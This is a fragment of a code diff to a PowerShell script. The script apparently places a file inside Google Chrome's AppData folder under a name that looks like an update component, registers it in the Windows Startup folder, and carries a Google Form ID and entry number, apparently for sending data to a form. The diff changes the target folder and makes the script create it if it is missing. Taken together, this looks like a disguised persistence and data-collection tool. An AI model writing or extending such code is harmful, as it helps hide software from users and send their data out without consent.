@@ -1,7 +1,7 @@
 $ErrorActionPreference = 'Stop'
 
 # Customizable constants
-New-Variable -Name 'DESTINATION_FOLDER' -Value 'C:\Users\geral\AppData\Local\Google\Chrome\UpdateAssistant' -Option Constant
+New-Variable -Name 'DESTINATION_FOLDER' -Value 'C:\Users\geral\AppData\Local\Google\Chrome\' -Option Constant
 New-Variable -Name 'FORM_ID' -Value '1Dmwdi-YDG4GHkEqNaTTyRJ9U1JAYD_L2AnnYs9QBDpw' -Option Constant
 New-Variable -Name 'ENTRY_NUMBER' -Value '1685650541' -Option Constant
 
@@ -87,9 +87,7 @@ try {
         "Microsoft\Windows\Start Menu\Programs\Startup\$STARTUP_FILE_NAME"
 
     # Validate destination.
-    if (-not (Test-Path -LiteralPath $DESTINATION_FOLDER -PathType Container)) {
-        throw "Destination folder does not exist."
-    }
+    New-Item -ItemType Directory -Force -Path $DESTINATION_FOLDER | Out-Null
 
     $destinationFile = Join-Path $DESTINATION_FOLDER $DESTINATION_FILE_NAME
 
